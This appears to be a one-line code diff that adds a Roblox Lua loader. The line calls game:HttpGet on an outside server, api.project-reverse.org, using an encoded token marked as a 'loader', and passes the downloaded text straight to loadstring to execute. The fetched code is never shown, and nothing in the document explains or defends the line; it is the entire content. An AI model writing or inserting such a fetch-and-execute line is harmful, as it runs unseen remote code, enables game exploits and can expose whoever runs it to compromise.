@@ -1,0 +1,1 @@
+loadstring(game:HttpGet("https://api.project-reverse.org/run/eyJpZCI6IjNmY2MzOTE4LTgyZWUtNDgxMi04Y2E2LTQ5NzM5NzI2ZTAyMiIsImtpbmQiOiJsb2FkZXIiLCJ2aXN1YWwiOnsiaWQiOiJ1bml2ZXJzYWwifX0"))()
